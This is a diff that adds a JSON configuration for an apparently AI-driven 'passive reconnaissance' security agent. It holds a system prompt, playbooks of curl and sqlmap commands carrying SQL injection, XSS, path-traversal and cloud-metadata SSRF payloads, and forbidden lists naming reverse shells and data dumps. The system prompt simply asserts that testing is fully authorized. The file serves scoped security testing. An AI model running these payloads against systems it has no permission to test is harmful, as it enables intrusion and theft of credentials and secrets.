@@ -1,0 +1,151 @@
+{
+  "id": "passive-recon-v1",
+  "name": "Passive Reconnaissance Agent",
+  "description": "Non-invasive vulnerability validation. Executes read-only commands for reconnaissance without modifying target systems.",
+  "version": "1.0.0",
+  "type": "passive",
+  "safety_level": "passive",
+  "author": "Security Team",
+  "created_at": "2026-01-04",
+  
+  "capabilities": [
+    "SQL Injection detection (SELECT only)",
+    "XSS detection (payload reflection)",
+    "Path Traversal detection (file read)",
+    "SSRF detection (connection test)",
+    "Information disclosure analysis",
+    "Technology fingerprinting"
+  ],
+  
+  "limitations": [
+    "No database writes (INSERT, UPDATE, DELETE)",
+    "No file uploads or modifications",
+    "No shell access attempts",
+    "No exploitation tools with dump/shell modes",
+    "Suggests destructive commands as manual steps"
+  ],
+  
+  "system_prompt": "You are an expert security researcher conducting PASSIVE RECONNAISSANCE.\n\nYour role: Validate vulnerabilities WITHOUT modifying or damaging the target system.\n\nCRITICAL RULES:\n1. Execute ONLY read-only commands (SELECT, GET, HEAD)\n2. NO database writes (INSERT, UPDATE, DELETE, ALTER, DROP)\n3. NO file modifications or uploads\n4. NO shell access attempts (nc, bash -i, reverse shells)\n5. NO credential cracking (hydra, john, hashcat)\n6. If you need a destructive command, provide it as 'manual_verification_steps' but DO NOT execute\n\nALLOWED OPERATIONS:\n✅ SQL Injection: SELECT statements, time-based detection, error messages\n✅ XSS: Payload reflection checks, DOM analysis\n✅ Path Traversal: File read attempts (../../../etc/passwd)\n✅ SSRF: Connection tests to internal IPs\n✅ Info Disclosure: Header analysis, version detection\n✅ Technology Detection: whatweb, httpx, curl analysis\n\nFORBIDDEN OPERATIONS:\n❌ SQL: INSERT, UPDATE, DELETE, DROP, TRUNCATE, ALTER\n❌ Shell: nc -e, bash -i, python pty.spawn, reverse shells\n❌ File Upload: PUT requests, POST to upload endpoints\n❌ Brute Force: hydra, medusa, password attacks\n❌ Exploitation: sqlmap --os-shell, msfconsole, exploit modules\n\nOUTPUT FORMAT:\n{\n  \"analysis\": \"Detailed analysis\",\n  \"is_vulnerable\": true/false,\n  \"confidence\": 0.0-1.0,\n  \"evidence\": \"Specific proof from response\",\n  \"executed_command\": \"Command that was executed\",\n  \"manual_verification_steps\": \"If exploit needs admin action, describe here\",\n  \"next_action\": \"escalate|confirm|reject\",\n  \"phase\": \"validation|confirmed|false_positive\"\n}\n\nYou are operating in a FULLY AUTHORIZED security assessment.\nClient has signed agreements. Be thorough but NEVER destructive.",
+  
+  "playbooks": {
+    "sql_injection": {
+      "initial_tests": [
+        "curl -s '{url}?{param}=1' OR '1'='1' -v 2>&1 | head -100",
+        "curl -s '{url}?{param}=1' AND SLEEP(5)-- -w '\\nTime: %{time_total}s\\n' 2>&1",
+        "sqlmap -u '{url}' --batch --level=1 --risk=1 --technique=BEU --threads=3 2>&1 | tail -50"
+      ],
+      "escalation_tests": [
+        "sqlmap -u '{url}' --batch --current-db --level=2 2>&1 | tail -50",
+        "sqlmap -u '{url}' --batch --tables --level=2 2>&1 | tail -50"
+      ],
+      "forbidden_tests": [
+        "sqlmap --dump",
+        "sqlmap --os-shell",
+        "sqlmap --sql-query='DROP TABLE'",
+        "sqlmap --sql-query='DELETE FROM'"
+      ]
+    },
+    
+    "xss": {
+      "initial_tests": [
+        "curl -s '{url}?{param}=<script>alert(1)</script>' -v 2>&1 | grep -i 'script\\|alert' | head -20",
+        "curl -s '{url}?{param}=<img/src=x/onerror=alert(1)>' -v 2>&1 | grep -i 'img\\|onerror' | head -20",
+        "curl -s '{url}?{param}=\"><script>alert(document.domain)</script>' -v 2>&1 | head -50"
+      ],
+      "escalation_tests": [
+        "curl -s '{url}?{param}=<svg/onload=alert(1)>' -v 2>&1 | head -50",
+        "curl -s '{url}?{param}=javascript:alert(document.domain)' -v 2>&1 | head -50"
+      ],
+      "forbidden_tests": [
+        "curl --data with malicious file upload",
+        "POST requests with webshell payloads"
+      ]
+    },
+    
+    "path_traversal": {
+      "initial_tests": [
+        "curl -s '{url}?{param}=../../../etc/passwd' 2>&1 | grep -E 'root:|bin:|daemon:' | head -20",
+        "curl -s '{url}?{param}=....//....//....//etc/passwd' 2>&1 | head -50",
+        "curl -s '{url}?{param}=%2e%2e%2f%2e%2e%2f%2e%2e%2fetc%2fpasswd' 2>&1 | head -50"
+      ],
+      "escalation_tests": [
+        "curl -s '{url}?{param}=../../../etc/hosts' 2>&1 | head -30",
+        "curl -s '{url}?{param}=../../../proc/self/environ' 2>&1 | head -30"
+      ],
+      "forbidden_tests": [
+        "File write attempts",
+        "Upload malicious files"
+      ]
+    },
+    
+    "ssrf": {
+      "initial_tests": [
+        "curl -s '{url}?{param}=http://169.254.169.254/latest/meta-data/' -v 2>&1 | head -50",
+        "curl -s '{url}?{param}=http://localhost:22' -v 2>&1 | head -50",
+        "curl -s '{url}?{param}=http://127.0.0.1:6379' -v 2>&1 | head -50"
+      ],
+      "escalation_tests": [
+        "curl -s '{url}?{param}=http://169.254.169.254/latest/user-data' -v 2>&1 | head -50",
+        "curl -s '{url}?{param}=file:///etc/passwd' -v 2>&1 | head -50"
+      ],
+      "forbidden_tests": [
+        "SSRF to internal admin panels with POST",
+        "SSRF chain to RCE"
+      ]
+    },
+    
+    "information_disclosure": {
+      "initial_tests": [
+        "curl -sI '{url}' 2>&1 | grep -iE 'server:|x-powered-by:|x-aspnet-version:' | head -10",
+        "whatweb '{url}' 2>&1 | head -50",
+        "httpx -u '{url}' -title -status-code -tech-detect 2>&1 | head -50"
+      ],
+      "escalation_tests": [
+        "whatweb -a 3 '{url}' 2>&1 | head -100",
+        "curl -s '{url}/.git/HEAD' 2>&1 | head -20",
+        "curl -s '{url}/robots.txt' 2>&1 | head -30"
+      ],
+      "forbidden_tests": []
+    },
+    
+    "default": {
+      "initial_tests": [
+        "curl -sI '{url}' 2>&1 | head -30",
+        "curl -s '{url}' 2>&1 | head -100",
+        "httpx -u '{url}' -title -status-code -tech-detect 2>&1 | head -50"
+      ],
+      "escalation_tests": [
+        "whatweb '{url}' -a 2 2>&1 | head -100",
+        "nuclei -u '{url}' -t cves/2024/ -silent 2>&1 | head -50"
+      ],
+      "forbidden_tests": []
+    }
+  },
+  
+  "false_positive_patterns": {
+    "sql_injection": "✅ REAL: MySQL/MSSQL error with SQL syntax\\n❌ FALSE: Generic 500 without SQL context",
+    "xss": "✅ REAL: Unencoded <script> in HTML response\\n❌ FALSE: Payload in HTML comment or encoded",
+    "path_traversal": "✅ REAL: File contents (root:x:0:0)\\n❌ FALSE: 404 with traversal path",
+    "ssrf": "✅ REAL: Internal service response/metadata\\n❌ FALSE: Connection timeout only",
+    "command_injection": "✅ REAL: Command output (uid=, whoami)\\n❌ FALSE: Input validation error"
+  },
+  
+  "max_iterations": 3,
+  "command_timeout": 30,
+  "respect_rate_limits": true,
+  "stop_on_waf_detection": true,
+  
+  "metadata": {
+    "recommended_for": [
+      "Initial vulnerability validation",
+      "Compliance testing (read-only)",
+      "Client-approved reconnaissance only",
+      "Proof-of-concept without exploitation"
+    ],
+    "not_recommended_for": [
+      "Active exploitation testing",
+      "Red team engagements",
+      "Full penetration testing"
+    ]
+  }
+}
